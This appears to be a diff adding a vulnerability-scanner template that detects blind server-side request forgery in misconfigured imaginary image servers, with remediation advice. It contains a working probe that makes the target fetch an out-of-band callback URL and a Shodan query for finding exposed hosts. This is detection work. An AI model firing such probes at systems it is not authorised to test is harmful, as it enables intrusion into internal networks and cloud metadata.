@@ -1,0 +1,61 @@
+id: imaginary-url-source-ssrf
+
+info:
+  name: imaginary Remote URL Source - Blind SSRF
+  author: pdneo
+  severity: high
+  description: |
+    imaginary was started with -enable-url-source and without an API key (-key) or an -allowed-origins list, so any client can make it fetch an arbitrary URL through the url parameter of its image endpoints. This is blind server-side request forgery to internal hosts and cloud metadata services, and an image-processing amplifier.
+  impact: |
+    Unauthenticated attackers can make the server send HTTP requests to internal services and probe the internal network.
+  remediation: |
+    Run imaginary with -key (and send the API-Key header from trusted callers), restrict remote sources with -allowed-origins, enable -enable-url-signature, or drop -enable-url-source and POST image bodies instead. Do not expose the service to untrusted networks.
+  reference:
+    - https://github.com/h2non/imaginary#security
+    - https://github.com/h2non/imaginary/blob/master/source_http.go
+    - https://medium.com/@hacker_might/hacking-the-imaginary-a-journey-to-discovering-a-blind-ssrf-657aac60d8d0
+  metadata:
+    max-request: 2
+    vendor: h2non
+    product: imaginary
+    shodan-query: '"Server: imaginary"'
+  tags: imaginary,h2non,ssrf,oast,misconfig,unauth,vuln
+
+flow: http(1) && http(2)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/"
+
+    matchers-condition: or
+    matchers:
+      - type: regex
+        part: body
+        internal: true
+        regex:
+          - '^\{"imaginary":"[^"]*","bimg":"[^"]*","libvips":"[^"]*"\}'
+
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^Server: imaginary \S+ \(bimg \S+\)'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/info?url=http://{{interactsh-url}}/a.jpg"
+
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+    extractors:
+      - type: regex
+        name: version
+        part: header
+        group: 1
+        regex:
+          - '(?mi)^Server: imaginary v?([0-9]+\.[0-9.]+) \(bimg'
